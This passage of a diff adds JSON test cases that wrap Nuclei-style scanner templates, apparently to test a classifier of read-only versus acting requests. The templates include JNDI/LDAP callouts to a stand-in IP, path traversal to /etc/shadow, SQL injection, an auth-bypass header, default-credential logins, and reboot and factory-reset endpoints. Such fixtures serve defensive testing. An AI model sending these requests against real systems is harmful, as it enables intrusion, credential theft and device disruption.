AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_stop_goform_formreboot",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/goform/formReboot\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_stop_cgi_bin_sysreboot_cgi",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/cgi-bin/sysReboot.cgi\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_stop_op_halt",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/admin/power.cgi?op=halt\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_write_factory_defaults",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/setup.cgi?todo=factorydefault\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_write_userdelete_do_id_1",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/admin/userDelete.do?id=1\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_write_op_del_id_1",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/admin/users.php?op=del&id=1\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_write_stacked_sql",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/item.php?id=1%3Balter%20user%20admin%20with%20password%20%27x%27\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_write_new_password",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/apply.cgi?newpass=x&confirm=x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": false,
+      "own_target": false,
+      "sentinel": false,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_sign_in_get_query",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/login.cgi?username=admin&password=admin\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": false,
+      "own_target": false,
+      "sentinel": false,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_sign_in_api",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/api/session/new?user=admin&pwd=admin\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": false,
+      "own_target": false,
+      "sentinel": false,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_bypass_header_x_middleware_subrequest",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/admin\"\n    headers:\n      x-middleware-subrequest: \"middleware:middleware:middleware\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_bypass_header_x_fmi_pe_extendedprivilege",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/fmi/xml/fmresultset.dtd\"\n    headers:\n      X-FMI-PE-ExtendedPrivilege: \"1\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_call_out_jndi_header",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/\"\n    headers:\n      X-Api-Version: \"${jndi:ldap://192.0.2.9/a}\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_call_out_jndi_user_agent",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/\"\n    headers:\n      User-Agent: \"${jndi:ldap://192.0.2.9/a}\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_call_out_encoded_url_parameter",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/proxy?url=http%3A%2F%2F192.0.2.9%2Fx\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_call_out_host_parameter",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/fetch?src=//192.0.2.9/x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_call_out_referer",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/\"\n    headers:\n      Referer: \"http://192.0.2.9/x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_reads_etc_shadow",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/download?file=..%2f..%2f..%2f..%2fetc%2fshadow\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_holds_the_database_sleep",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/item.php?id=1%20AND%20SLEEP(600)\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_exports_the_database",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/api/v1/database/export\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_runs_a_command",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/AdminPage/conf/runCmd\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_reboots_in_capitals",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/cgi-bin/FORMREBOOT\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_reboots_in_two_parts",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/api/re-boot\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_deletes_in_the_middle_of_the_path",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/users/delete/1/view\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_adds_a_user",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/cgi-bin/adduser.cgi\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_deletes_a_user",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/cgi-bin/deluser\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_sets_a_value",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/api/setLevel/3\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_opens_the_setup",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/setup/index.html\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_turns_a_relay_on",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/relay/1/on\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_signs_in_as_another",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/accounts/loginAs/1\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_writes_the_memory_to_a_file",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/actuator/heapdump\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_reads_the_password_file",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/etc/passwd\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_reads_a_backup",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/site.sql\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_reads_a_hidden_file",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/.env\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_hands_a_request_to_another_host",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/relay/192.0.2.9/x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_hands_a_request_on_by_name",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/proxy/example.com/x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_a_parameter",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/login.jsp;jsessionid=1/x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_climbs",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/static/../admin/x\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_a_doubled_slash",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/a//b\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_a_single_dot",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/a/./b\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_an_encoded_letter",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/%61bout\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_a_random_word",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/{{randstr}}\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_from_a_variable",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nvariables:\n  p: reboot\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/{{p}}\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": false,
+      "own_target": false,
+      "sentinel": false,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_a_letter_of_another_script",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/\\uff52eboot\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_with_a_fragment",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/a#b\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_path_of_201_characters",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_the_second_request_acts",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/about\"\n      - \"{{BaseURL}}/goform/formReboot\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_the_second_block_acts",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nhttp:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/about\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n  - method: GET\n    path:\n      - \"{{BaseURL}}/goform/formReboot\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
+      "sentinel": true,
+      "unjudged": false
+    },
+    {
+      "name": "unjudged_the_older_block_name",
+      "template": "id: cve-2026-99999\ninfo:\n  name: Sample - Flaw\n  author: x\n  severity: high\n  tags: cve,cve2026\nrequests:\n  - method: GET\n    path:\n      - \"{{BaseURL}}/goform/formReboot\"\n    matchers:\n      - type: word\n        words: [\"marker-of-the-flaw\"]\n",
+      "read_only": true,
+      "own_target": true,
